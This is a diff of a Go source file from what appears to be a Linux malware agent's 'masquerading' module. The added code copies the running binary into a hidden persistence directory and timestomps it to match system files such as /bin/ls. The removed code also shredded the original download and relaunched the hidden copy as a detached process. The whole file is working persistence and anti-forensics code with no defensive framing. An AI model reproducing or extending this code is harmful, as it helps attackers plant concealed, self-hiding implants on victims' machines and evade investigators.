@@ -1,15 +1,13 @@
 //go:build linux
-// +build linux
 
 package masquerading
 
 import (
+	"Billy/agent/internal/pathutil"
 	"Billy/domain/constants"
+	"fmt"
 	"os"
-	"os/exec"
-	"path/filepath"
-	"strings"
-	"syscall"
+	"time"
 )
 
 type linuxMasquerading struct{}
@@ -18,57 +16,57 @@ func newMasquerading() Masquerading {
 	return &linuxMasquerading{}
 }
 
-func (m *linuxMasquerading) MigrateAndHide(originalPath string) error {
-	err := os.MkdirAll(constants.PersistenceDir_Linux, 0700)
+func (m *linuxMasquerading) Relocate() (string, error) {
+	if err := os.MkdirAll(constants.PersistenceDir_Linux, 0700); err != nil {
+		return "", fmt.Errorf("cannot create persistence dir: %w", err)
+	}
+
+	selfPath, err := os.Executable()
 	if err != nil {
-		return err
+		return "", fmt.Errorf("cannot resolve self path: %w", err)
 	}
 
-	selfData, err := os.ReadFile(originalPath)
+	if pathutil.SamePath(selfPath, constants.HiddenPath_Linux) {
+		return constants.HiddenPath_Linux, nil
+	}
+
+	selfData, err := os.ReadFile(selfPath)
 	if err != nil {
-		return err
+		return "", fmt.Errorf("cannot read self: %w", err)
 	}
 
-	tempPath := filepath.Join(constants.PersistenceDir_Linux, constants.PersistenceName_Linux)
-	err = os.WriteFile(tempPath, selfData, 0755)
+	tmpPath := constants.HiddenPath_Linux + ".tmp"
+	if err := os.WriteFile(tmpPath, selfData, 0755); err != nil {
+		return "", fmt.Errorf("cannot write staging copy: %w", err)
+	}
+
+	if err := os.Rename(tmpPath, constants.HiddenPath_Linux); err != nil {
+		_ = os.Remove(tmpPath)
+		return "", fmt.Errorf("cannot place final copy: %w", err)
+	}
+
+	info, err := os.Stat(constants.HiddenPath_Linux)
 	if err != nil {
-		return err
+		return "", fmt.Errorf("final file missing: %w", err)
+	}
+	if info.Size() == 0 {
+		return "", fmt.Errorf("final file is empty")
 	}
 
-	os.Remove(constants.HiddenPath_Linux)
-	err = os.Rename(tempPath, constants.HiddenPath_Linux)
-	if err != nil {
-		os.WriteFile(constants.HiddenPath_Linux, selfData, 0755)
-		os.Remove(tempPath)
+	return constants.HiddenPath_Linux, nil
+}
+
+func Camouflage(path string) error {
+	refTime := time.Now().Add(-96 * time.Hour)
+	for _, ref := range []string{"/usr/bin/dbus-daemon", "/bin/ls", "/etc/passwd"} {
+		if info, err := os.Stat(ref); err == nil {
+			refTime = info.ModTime()
+			break
+		}
 	}
+	return os.Chtimes(path, refTime, refTime)
+}
 
-	exec.Command("touch", "-r", "/bin/ls", constants.HiddenPath_Linux).Run()
-
-	if strings.Contains(strings.ToLower(originalPath), "download") ||
-		strings.Contains(strings.ToLower(originalPath), "tmp") ||
-		strings.Contains(strings.ToLower(originalPath), "desktop") {
-
-		exec.Command("shred", "-u", "-z", originalPath).Run()
-		os.Remove(originalPath)
-	}
-
-	cmd := exec.Command(constants.HiddenPath_Linux)
-	cmd.Stdin = nil
-	cmd.Stdout = nil
-	cmd.Stderr = nil
-
-	cmd.SysProcAttr = &syscall.SysProcAttr{
-		Setsid: true,
-	}
-
-	err = cmd.Start()
-	if err != nil {
-		return err
-	}
-
-	if cmd.Process != nil {
-		cmd.Process.Release()
-	}
-
-	return nil
+func (m *linuxMasquerading) Camouflage(path string) error {
+	return Camouflage(path)
 }
